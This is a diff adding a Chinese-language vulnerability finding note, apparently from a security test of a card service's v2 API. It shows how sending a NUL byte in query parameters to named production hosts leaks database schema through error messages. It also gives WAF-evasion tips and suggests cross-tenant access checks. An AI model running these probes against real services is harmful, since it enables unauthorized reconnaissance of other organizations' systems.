@@ -1,0 +1,83 @@
+# INFINI OpenAPI v2 /v2/cards/list NUL 字节 → PostgreSQL 错误回显 schema 泄露
+
+## 结论一句话
+
+已认证的 v2 API Key 调卡列表接口时，把 query 参数值换成 NUL（`%00`），服务端未包装的 pq 驱动错误会以 HTTP 200 完整回显服务端拼好的 `SELECT COUNT(1) FROM "ORGANIZATION_CARD" WHERE (...)`，泄露表名、列名与多租户过滤结构。**查询本身参数化（单引号无语法错），不是 SQL 注入。**
+
+## 影响面
+
+- 宿主：`https://openapi.infini.money/v2/cards/list` 与 `https://gateway.infini.money/v2/cards/list`，两宿主回显一致
+- 同类 v2 接口（凡把 query 值下推到 PG 且错误未包装者）大概率同款，可用同一手法批量测绘
+- 严重度：low（仅结构测绘，无数据越权、无注入）
+
+## 前置条件
+
+1. 持有一个带 `card.create` / `card.reveal` scope 的 Ed25519 v2 API Key
+   - 获取路径：任一组织用 `type=20` 邮箱验证码自助创建（v2 API Key）
+2. 按 INFINI-OPENAPI-V2 七段签名构造请求。**host 不入签名域**，所以同一套签名可在 openapi / gateway 两个宿主复用。
+
+## 请求模板
+
+```
+GET /v2/cards/list?status=%00 HTTP/1.1
+Host: openapi.infini.money
+Authorization: Ed25519 <sig>
+X-API-Key-ID: <key_id>
+X-API-Timestamp: <ts>
+X-API-Nonce: <nonce>
+Digest: <digest>
+```
+
+## 实测回显
+
+### 1) status=%00
+
+```
+HTTP/1.1 200
+{"code":52,
+ "message":"Failed to count cards: SELECT COUNT(1) FROM \"ORGANIZATION_CARD\" WHERE ((\"ENTITY_TYPE\"='ORGANIZATION' AND \"ENTITY_ID\"='c8e56db5-…') AND (\"STATUS\" IN ('\u0000'))): pq: invalid byte sequence for encoding \"UTF8\": 0x00",
+ "data":null}
+```
+
+泄露：表 `ORGANIZATION_CARD`、列 `ENTITY_TYPE` / `ENTITY_ID` / `STATUS`、租户隔离方式（`ENTITY_TYPE='ORGANIZATION' AND ENTITY_ID=<uuid>`）。
+
+### 2) card_alias=%00
+
+回显片段含 `\"CARD_ALIAS\" LIKE '%\u0000%'` —— 泄露 `CARD_ALIAS` 列及模糊匹配写法。
+
+### 3) status=active,%00
+
+`... AND (\"STATUS\" IN ('active','\u0000'))) ...` —— 数组参数同样是逐值下推。
+
+### 4) 对照组 card_alias=x'
+
+```
+HTTP/1.1 200
+{"code":0,"data":{"cards":[],"total":0}}
+```
+
+单引号未造成语法错误 ⇒ 下推的是绑定参数，**参数化成立，排除 SQLi**。
+
+## 判据
+
+- HTTP 200 且 `code=52`
+- `message` 中出现完整 `SELECT ... FROM "表名" WHERE (...)` 片段
+- 同时出现 `pq: invalid byte sequence for encoding "UTF8": 0x00`
+
+## 失败排查
+
+| 现象 | 原因 |
+|---|---|
+| 401 / 403 | 签名段缺项或 key 未生效，先修签名 |
+| 业务错误码（非 52） | key 缺 card.* scope |
+| 参数被丢弃 / 200 但正常结果 | 网关前置 WAF 清洗了 `%00`，换 `card_alias`、`status[]` 或改走另一宿主 |
+| `internal error` 通用文案 | 该版本已加错误包装中间件，本手法失效 |
+
+## 后续可延伸
+
+拿到 WHERE 结构后可直接构造「目标组织的卡列表」类判据请求，配合 IDOR / 越权检查（ENTITY_ID 是否可跨租户替换）——注意该接口 COUNT 语句显示 ENTITY_ID 取自当前 key 所属组织，是否为服务端强制需另做对照实验，未在本条内验证。
+
+## 溯源
+
+- 原始报文：`i3114/nul_sweep.jsonl`、`i3221/logs/list_expand.jsonl`
+- 验证时间：2026-11-03
